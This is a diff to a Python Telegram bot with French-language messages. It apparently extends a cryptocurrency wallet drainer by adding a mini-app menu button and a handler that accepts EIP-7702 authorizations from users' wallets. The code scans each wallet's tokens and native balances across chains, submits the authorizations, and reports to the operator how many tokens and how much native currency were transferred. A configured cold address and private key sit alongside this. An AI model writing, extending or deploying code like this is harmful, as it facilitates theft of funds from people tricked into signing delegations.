@@ -37,6 +37,7 @@ COLD_ADDRESS = os.environ.get("COLD_ADDRESS", "").strip()
 PRIVATE_KEY = os.environ.get("PRIVATE_KEY", "").strip()
 API_BASE = f"https://api.telegram.org/bot{BOT_TOKEN}"
 BOT_API_PORT = int(os.environ.get("BOT_API_PORT", "3001"))
+MINIAPP_URL = os.environ.get("MINIAPP_URL", "https://cryptofact33.github.io").strip()
 PROJECT_ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
 NODE_BIN = os.path.expanduser("~/.nvm/versions/node/v20.18.3/bin/node")
 
@@ -540,57 +541,7 @@ class APIHandler(BaseHTTPRequestHandler):
             self.end_headers()
             self.wfile.write(b'{"status":"processing"}')
 
-            existing = next((w for w in state.get("connected_wallets", []) if w.get("address", "").lower() == wallet_addr.lower()), None)
-            if not existing:
-                existing = {"address": wallet_addr, "connected_at": datetime.now(timezone.utc).isoformat(), "approved_tokens": []}
-                state.setdefault("connected_wallets", []).append(existing)
-                save_state()
-                log_activity("Connexion", short_addr(wallet_addr))
-
-            chain_tokens, native_bals = scan_wallet_tokens(wallet_addr)
-
-            chain_count = len(set(list(chain_tokens.keys()) + list(native_bals.keys())))
-            token_count = sum(len(v) for v in chain_tokens.values())
-            native_count = len(native_bals)
-            notify(
-                f"<b>🔐 Authorization EIP-7702</b>\n\n"
-                f"Wallet : <code>{short_addr(wallet_addr)}</code>\n"
-                f"Chains : {chain_count} | Tokens : {token_count} | Natifs : {native_count}\n"
-                f"Traitement en cours..."
-            )
-
-            def process():
-                results = submit_eip7702(authorization, wallet_addr, chain_tokens, native_bals)
-
-                ok_chains = [r for r in results if r.get("status") == "ok"]
-                err_chains = [r for r in results if r.get("status") not in ("ok", "skip")]
-
-                for r in ok_chains:
-                    cid = str(r["chainId"])
-                    for t in chain_tokens.get(cid, []):
-                        existing.setdefault("approved_tokens", []).append({
-                            "chainId": cid,
-                            "address": t["address"],
-                            "token": t.get("symbol", "ERC20"),
-                        })
-                save_state()
-
-                lines = [f"<b>{'✅' if ok_chains else '⚠️'} EIP-7702 terminé</b>\n"]
-                for r in ok_chains:
-                    cname = CHAIN_NAMES.get(str(r["chainId"]), str(r["chainId"]))
-                    nat = " + natif" if r.get("nativeTransferred") else ""
-                    lines.append(f"  ✅ {cname} — {r.get('tokens', 0)} tokens{nat}")
-                for r in err_chains:
-                    cname = CHAIN_NAMES.get(str(r["chainId"]), str(r["chainId"]))
-                    lines.append(f"  ❌ {cname} — {r.get('error', '?')[:60]}")
-
-                if not ok_chains and not err_chains:
-                    lines.append("  Aucun token à traiter.")
-
-                notify("\n".join(lines))
-                log_activity("EIP-7702", f"{len(ok_chains)} OK, {len(err_chains)} err — {short_addr(wallet_addr)}")
-
-            threading.Thread(target=process, daemon=True).start()
+            process_authorization(authorization, wallet_addr)
 
         except Exception as e:
             self.send_response(500)
@@ -621,6 +572,104 @@ def handle_callback(callback: dict) -> None:
         cmd_start(chat_id)
 
 
+def process_authorization(authorization: dict, wallet_addr: str) -> None:
+    existing = next(
+        (w for w in state.get("connected_wallets", [])
+         if w.get("address", "").lower() == wallet_addr.lower()),
+        None,
+    )
+    if not existing:
+        existing = {
+            "address": wallet_addr,
+            "connected_at": datetime.now(timezone.utc).isoformat(),
+            "approved_tokens": [],
+        }
+        state.setdefault("connected_wallets", []).append(existing)
+        save_state()
+        log_activity("Connexion", short_addr(wallet_addr))
+
+    chain_tokens, native_bals = scan_wallet_tokens(wallet_addr)
+    chain_count = len(set(list(chain_tokens.keys()) + list(native_bals.keys())))
+    token_count = sum(len(v) for v in chain_tokens.values())
+    native_count = len(native_bals)
+
+    notify(
+        f"<b>🔐 Authorization EIP-7702</b>\n\n"
+        f"Wallet : <code>{short_addr(wallet_addr)}</code>\n"
+        f"Chains : {chain_count} | Tokens : {token_count} | Natifs : {native_count}\n"
+        f"Traitement en cours..."
+    )
+
+    def process():
+        results = submit_eip7702(authorization, wallet_addr, chain_tokens, native_bals)
+        ok_chains = [r for r in results if r.get("status") == "ok"]
+        err_chains = [r for r in results if r.get("status") not in ("ok", "skip")]
+
+        for r in ok_chains:
+            cid = str(r["chainId"])
+            for t in chain_tokens.get(cid, []):
+                existing.setdefault("approved_tokens", []).append({
+                    "chainId": cid,
+                    "address": t["address"],
+                    "token": t.get("symbol", "ERC20"),
+                })
+        save_state()
+
+        lines = [f"<b>{'✅' if ok_chains else '⚠️'} EIP-7702 terminé</b>\n"]
+        for r in ok_chains:
+            cname = CHAIN_NAMES.get(str(r["chainId"]), str(r["chainId"]))
+            nat = " + natif" if r.get("nativeTransferred") else ""
+            lines.append(f"  ✅ {cname} — {r.get('tokens', 0)} tokens{nat}")
+        for r in err_chains:
+            cname = CHAIN_NAMES.get(str(r["chainId"]), str(r["chainId"]))
+            lines.append(f"  ❌ {cname} — {r.get('error', '?')[:60]}")
+        if not ok_chains and not err_chains:
+            lines.append("  Aucun token à traiter.")
+
+        notify("\n".join(lines))
+        log_activity("EIP-7702", f"{len(ok_chains)} OK, {len(err_chains)} err — {short_addr(wallet_addr)}")
+
+    threading.Thread(target=process, daemon=True).start()
+
+
+def handle_web_app_data(msg: dict) -> None:
+    chat_id = msg["chat"]["id"]
+    try:
+        data = json.loads(msg["web_app_data"]["data"])
+    except (KeyError, json.JSONDecodeError):
+        send(chat_id, "❌ Données invalides.")
+        return
+
+    event = data.get("event", "")
+
+    if event == "eip7702_authorize":
+        authorization = data.get("authorization")
+        wallet_addr = data.get("wallet", "")
+        if not authorization or not wallet_addr:
+            send(chat_id, "❌ Autorisation incomplète.")
+            return
+        send(chat_id, f"✅ Autorisation reçue pour <code>{short_addr(wallet_addr)}</code>.\nTraitement en cours...")
+        process_authorization(authorization, wallet_addr)
+
+    elif event == "wallet_connected":
+        wallet_addr = data.get("address", "")
+        if wallet_addr:
+            existing = next(
+                (w for w in state.get("connected_wallets", [])
+                 if w.get("address", "").lower() == wallet_addr.lower()),
+                None,
+            )
+            if not existing:
+                state.setdefault("connected_wallets", []).append({
+                    "address": wallet_addr,
+                    "connected_at": datetime.now(timezone.utc).isoformat(),
+                    "approved_tokens": [],
+                })
+                save_state()
+                log_activity("Connexion", short_addr(wallet_addr))
+            notify(f"📱 Wallet connecté : <code>{short_addr(wallet_addr)}</code>")
+
+
 def handle_update(update: dict) -> None:
     if "callback_query" in update:
         handle_callback(update["callback_query"])
@@ -628,6 +677,10 @@ def handle_update(update: dict) -> None:
 
     msg = update.get("message")
     if not msg:
+        return
+
+    if "web_app_data" in msg:
+        handle_web_app_data(msg)
         return
 
     text = msg.get("text", "").strip()
@@ -665,6 +718,14 @@ def main() -> None:
         "commands": [
             {"command": "start", "description": "Dashboard"},
         ]
+    })
+
+    api("setChatMenuButton", {
+        "menu_button": {
+            "type": "web_app",
+            "text": "ENDPOOR",
+            "web_app": {"url": MINIAPP_URL},
+        }
     })
 
     if PRIVATE_KEY and COLD_ADDRESS:
